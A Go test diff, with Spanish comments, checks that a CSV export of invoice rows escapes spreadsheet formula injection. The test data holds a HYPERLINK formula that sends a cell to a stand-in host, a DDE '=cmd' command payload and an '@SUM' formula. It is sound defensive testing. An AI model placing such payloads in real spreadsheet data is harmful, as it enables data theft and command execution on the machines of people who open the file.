@@ -42,3 +42,22 @@ func TestExcelYCSV(t *testing.T) {
 		t.Fatalf("%s", s)
 	}
 }
+
+// Una razón social o un nombre de archivo que empieza como fórmula no llega a la planilla como tal.
+func TestCSVNoDejaPasarFormulas(t *testing.T) {
+	var c bytes.Buffer
+	filas := []Fila{{ID: 1, Archivo: `=HYPERLINK("https://malo/?d="&B2;"Ver")`, C: modelo.Comprobante{Tipo: 1, Fecha: "@SUM(1+1)",
+		RazonSocialEmisor: "=cmd|' /C calc'!A0", Total: -12100000, Moneda: "PES", Cotizacion: 1}}}
+	if err := CSV(&c, filas); err != nil {
+		t.Fatal(err)
+	}
+	s := c.String()
+	for _, malo := range []string{";=cmd", ";@SUM", `;"=HYPER`, ";=HYPER"} {
+		if strings.Contains(s, malo) {
+			t.Fatalf("pasó una fórmula (%s): %s", malo, s)
+		}
+	}
+	if !strings.Contains(s, "'=cmd") || !strings.Contains(s, "'@SUM") {
+		t.Fatalf("las celdas peligrosas van con apóstrofo: %s", s)
+	}
+}
